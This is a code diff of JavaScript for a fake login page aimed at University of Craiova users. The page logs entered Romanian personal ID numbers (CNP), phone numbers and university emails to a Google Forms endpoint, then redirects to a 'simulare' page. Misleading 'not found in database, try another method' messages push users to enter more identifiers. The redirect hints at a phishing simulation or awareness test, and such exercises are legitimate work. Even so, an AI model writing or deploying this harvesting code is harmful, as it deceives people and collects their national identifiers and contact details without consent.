@@ -4,10 +4,10 @@ var entryEvent = "entry.2087877708";
 var entryUser = "entry.564419686";
 var entryTimestamp = "entry.1170617767";
 
-// ===== TIMP DESCHIDERE PAGINĂ =====
+// ===== TIME START =====
 var pageOpenTime = Date.now();
 
-// ===== GOOGLE FORMS SEND =====
+// ===== HELP FUNCTION =====
 function sendToGoogleForms(eventType, username, extraTime) {
 
     var ts = new Date().toISOString().replace("T", " ").substring(0, 19);
@@ -45,19 +45,18 @@ function sendToGoogleForms(eventType, username, extraTime) {
     f.submit();
 }
 
-// ===== PAGE OPENED (DOAR O DATĂ / BROWSER) =====
+// ===== PAGE OPENED (once per browser) =====
 if (!localStorage.getItem("page_opened_sent")) {
     sendToGoogleForms("page_opened", "");
     localStorage.setItem("page_opened_sent", "1");
 }
 
-// ===== COUNTER GLOBAL LOCAL =====
-let successCount = parseInt(localStorage.getItem("success_users") || "0");
+// ===== IMPORTANT FLAGS =====
+let successAlreadySent = false;
 
-// ===== MAIN LOGIC =====
-$(document).ready(function() {
+$(document).ready(function () {
 
-    $("#frmVerCnp").on("submit", function(event) {
+    $("#frmVerCnp").on("submit", function (event) {
         event.preventDefault();
 
         var inputVal = $("#inputCNP").val().trim().toLowerCase();
@@ -66,24 +65,26 @@ $(document).ready(function() {
 
         errorContainer.hide();
 
-        // ===== VALIDARI =====
+        // ===== VALIDATION RULES =====
         var cnpPattern = /^\d{13}$/;
         var phonePattern = /^(07\d{8}|02\d{8}|03\d{8}|\+407\d{8})$/;
 
         var isStudent = /^[a-z\-]+\.[a-z\-]+\.[a-z0-9]{3}@student\.ucv\.ro$/.test(inputVal);
         var isProfessor = /^[a-z\.\-]+@(edu\.ucv\.ro|inf\.ucv\.ro|ucv\.ro|adm\.ucv\.ro)$/.test(inputVal);
 
-        // ===== 1. USER ENTERED (fiecare input) =====
-        sendToGoogleForms("user_entered", inputVal);
+        // ===== USER ENTERED (ONLY VALID ATTEMPTS) =====
+        if (inputVal.length > 3) {
+            sendToGoogleForms("user_entered", inputVal);
+        }
 
-        // ===== 2. TIMP REACTION (la fiecare input valid) =====
+        // ===== REACTION TIME =====
         var reactionTime = ((Date.now() - pageOpenTime) / 1000).toFixed(2);
 
-        // ===== VALIDARE SUCCES =====
+        // ===== SUCCESS FUNCTION (ANTI DUPLICATE) =====
         function success(type) {
 
-            successCount++;
-            localStorage.setItem("success_users", successCount);
+            if (successAlreadySent) return; // IMPORTANT: no duplicates
+            successAlreadySent = true;
 
             sendToGoogleForms(
                 "login_success_" + type,
@@ -92,7 +93,7 @@ $(document).ready(function() {
             );
         }
 
-        // ===== LOGICA TA ORIGINALA =====
+        // ===== VALIDATION LOGIC =====
         if (cnpPattern.test(inputVal)) {
             success("cnp");
             window.location.href = "simulare.html?tip_cont=cnp";
@@ -117,20 +118,15 @@ $(document).ready(function() {
             return;
         }
 
-        // ===== ERORI =====
+        // ===== ERRORS =====
         if (inputVal.length <= 3) {
             errorText.html(
-                "Codul introdus a returnat date conflictuale!<br>" +
-                "Folosiți altă modalitate de conectare!<br>" +
-                "În cazul în care considerați necesar anunțați administratorii aplicației!"
+                "Cod invalid sau incomplet.<br>Încercați din nou."
             );
         } else {
             errorText.html(
-                "Codul introdus de dumneavoastră nu se regăsește în baza de date!<br>" +
-                "<ul style='margin-top: 5px; padding-left: 20px; text-align: left; list-style-type: disc;'>" +
-                "<li>Încercați altă metodă de conectare!</li>" +
-                "<li>Verificați datele introduse!</li>" +
-                "</ul>"
+                "Codul introdus nu se regăsește în baza de date.<br>" +
+                "Verificați datele sau încercați altă metodă."
             );
         }
 
